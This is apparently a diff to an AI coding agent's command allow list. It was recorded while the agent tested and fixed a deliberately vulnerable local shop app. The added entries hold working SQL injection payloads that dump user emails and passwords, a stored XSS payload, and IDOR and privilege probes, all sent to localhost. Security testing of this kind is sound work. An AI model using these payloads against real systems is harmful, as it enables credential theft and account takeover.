@@ -3,7 +3,33 @@
     "allow": [
       "Bash(docker --version)",
       "Bash(docker compose *)",
-      "Bash(docker info *)"
+      "Bash(docker info *)",
+      "PowerShell(try { \\(Invoke-RestMethod -Uri http://localhost:5000/ -TimeoutSec 5\\) | ConvertTo-Json } catch { \"ERR: $\\($_.Exception.Message\\)\" })",
+      "PowerShell($encoded = [System.Web.HttpUtility]::UrlEncode\\(\"' UNION SELECT id::text, email, password, role::text FROM users--\"\\); try { Invoke-RestMethod -Uri \"http://localhost:5000/api/products?search=$encoded\" -TimeoutSec 5 | ConvertTo-Json -Depth 4 } catch { \"ERR: $\\($_.Exception.Message\\)\"; $_.ErrorDetails.Message })",
+      "PowerShell(try { Invoke-RestMethod -Uri http://127.0.0.1:5000/ -TimeoutSec 5 | ConvertTo-Json } catch { \"ERR: $\\($_.Exception.Message\\)\" })",
+      "Bash(docker exec *)",
+      "PowerShell(Get-NetTCPConnection *)",
+      "PowerShell(try { Invoke-RestMethod -Uri http://localhost:5001/ -TimeoutSec 5 | ConvertTo-Json } catch { \"ERR: $\\($_.Exception.Message\\)\" })",
+      "PowerShell(Add-Type -AssemblyName System.Web; $payload = [System.Web.HttpUtility]::UrlEncode\\(\"%' UNION SELECT id, email, password, role, NULL FROM users--\"\\); $r = Invoke-RestMethod -Uri \"http://localhost:5001/api/products?search=$payload\" -TimeoutSec 5; $r | ConvertTo-Json -Depth 4)",
+      "PowerShell($body = @{ email='user1@test.com'; password='12345' } | ConvertTo-Json; $r = Invoke-RestMethod -Uri http://localhost:5001/api/login -Method Post -Body $body -ContentType 'application/json'; $script:U1TOKEN = $r.token; $r.user | ConvertTo-Json; \"TOKEN=$\\($script:U1TOKEN.Substring\\(0,30\\)\\)...\")",
+      "PowerShell($body = @{ email='admin@test.com'; password='12345' } | ConvertTo-Json; $r = Invoke-RestMethod -Uri http://localhost:5001/api/login -Method Post -Body $body -ContentType 'application/json'; $script:ADMINTOKEN = $r.token; $r.user | ConvertTo-Json; \"TOKEN=$\\($script:ADMINTOKEN.Substring\\(0,30\\)\\)...\")",
+      "PowerShell(Add-Type -AssemblyName System.Web; $payload = [System.Web.HttpUtility]::UrlEncode\\(\"xx%' UNION SELECT id, email, password, role FROM users--\"\\); try { $r = Invoke-RestMethod -Uri \"http://localhost:5001/api/products?search=$payload\" -TimeoutSec 5; $r | ConvertTo-Json -Depth 4 } catch { $_.ErrorDetails.Message })",
+      "PowerShell($b = @{email='user1@test.com';password='12345'}|ConvertTo-Json; $t = \\(Invoke-RestMethod -Uri http://localhost:5001/api/login -Method Post -Body $b -ContentType 'application/json'\\).token; \"user1 ord3 \\(belongs to user2\\):\"; try { Invoke-RestMethod -Uri http://localhost:5001/api/orders/3 -Headers @{Authorization=\"Bearer $t\"} | ConvertTo-Json } catch { $_.ErrorDetails.Message }; \"user1 admin endpoint:\"; try { Invoke-RestMethod -Uri http://localhost:5001/api/admin/users -Headers @{Authorization=\"Bearer $t\"} | ConvertTo-Json -Depth 4 } catch { $_.ErrorDetails.Message })",
+      "PowerShell($b = @{email='user1@test.com';password='12345'}|ConvertTo-Json; $t = \\(Invoke-RestMethod -Uri http://localhost:5001/api/login -Method Post -Body $b -ContentType 'application/json'\\).token; \"POST review with XSS payload:\"; $rev = @{content='<img src=x onerror=alert\\(1\\)><script>alert\\(/XSS/\\)</script>'}|ConvertTo-Json; try { Invoke-RestMethod -Uri http://localhost:5001/api/products/1/reviews -Method Post -Body $rev -ContentType 'application/json' -Headers @{Authorization=\"Bearer $t\"} | ConvertTo-Json } catch { $_.ErrorDetails.Message }; \"GET reviews back:\"; Invoke-RestMethod -Uri http://localhost:5001/api/products/1/reviews | ConvertTo-Json -Depth 3)",
+      "PowerShell($b = @{email='user1@test.com';password='12345'}|ConvertTo-Json; $t = \\(Invoke-RestMethod -Uri http://localhost:5001/api/login -Method Post -Body $b -ContentType 'application/json'\\).token; \"user1 updating order 3 \\(user2's\\) with negative qty:\"; $upd = @{quantity=-99999}|ConvertTo-Json; try { Invoke-RestMethod -Uri http://localhost:5001/api/orders/3/quantity -Method Put -Body $upd -ContentType 'application/json' -Headers @{Authorization=\"Bearer $t\"} | ConvertTo-Json } catch { $_.ErrorDetails.Message })",
+      "PowerShell(\"weak password registration \\(single char\\):\"; $w = @{email=\"weak$\\(Get-Random\\)@test.com\";password='a'}|ConvertTo-Json; try { Invoke-RestMethod -Uri http://localhost:5001/api/register -Method Post -Body $w -ContentType 'application/json' | ConvertTo-Json } catch { $_.ErrorDetails.Message }; \"\"; \"5 rapid login attempts \\(rate limit check\\):\"; 1..5 | ForEach-Object { $b = @{email='nobody@test.com';password=\"wrong$_\"}|ConvertTo-Json; try { Invoke-RestMethod -Uri http://localhost:5001/api/login -Method Post -Body $b -ContentType 'application/json' } catch { \"attempt $_ : $\\($_.Exception.Response.StatusCode\\)\" } })",
+      "PowerShell($bytes = New-Object byte[] 48; \\(New-Object System.Security.Cryptography.RNGCryptoServiceProvider\\).GetBytes\\($bytes\\); [Convert]::ToBase64String\\($bytes\\))",
+      "PowerShell(\"=== 1. Seeded user can still log in ===\"; $b = @{email='user1@test.com';password='12345'}|ConvertTo-Json; try { $r = Invoke-RestMethod -Uri http://localhost:5001/api/login -Method Post -Body $b -ContentType 'application/json'; \"OK: token issued \\(id=$\\($r.user.id\\), role=$\\($r.user.role\\)\\)\" } catch { \"FAIL: $\\($_.Exception.Message\\)\"; $_.ErrorDetails.Message })",
+      "PowerShell(\"=== 2. SQLi error no longer leaks stack/SQL ===\"; try { $r = Invoke-WebRequest -Uri \"http://localhost:5001/api/products?search=%27\" -UseBasicParsing; \"HTTP $\\($r.StatusCode\\), body: $\\($r.Content\\)\" } catch { \"HTTP $\\($_.Exception.Response.StatusCode.value__\\), body: $\\($_.ErrorDetails.Message\\)\" })",
+      "PowerShell(docker exec vulnerable-shop-db *)",
+      "PowerShell($b = @{email='user1@test.com';password='12345'}|ConvertTo-Json; $T = \\(Invoke-RestMethod -Uri http://localhost:5001/api/login -Method Post -Body $b -ContentType 'application/json'\\).token; \"=== 7. Stored XSS \\(review with <script>\\) ===\"; $rev = @{content='<img src=x onerror=alert\\(1\\)><script>alert\\(/XSS/\\)</script>'}|ConvertTo-Json; $r = Invoke-RestMethod -Uri http://localhost:5001/api/products/2/reviews -Method Post -Body $rev -ContentType 'application/json' -Headers @{Authorization=\"Bearer $T\"}; \"stored content: $\\($r.content\\)\"; \"\\(should be HTML-escaped entities, not raw < >\\)\")",
+      "PowerShell(Out-Null *)",
+      "Bash(git check-ignore *)",
+      "Bash(awk '{print $9}')",
+      "Bash(grep -v \"^$\")",
+      "Bash(grep -v \"^total\\\\|^d.*\\\\.$\\\\|^d.*\\\\.\\\\.$\")",
+      "Bash(awk '{print $5, $9}')",
+      "Bash(awk 'NR>1 && !/^d/ {print $5, $9}')"
     ]
   }
 }
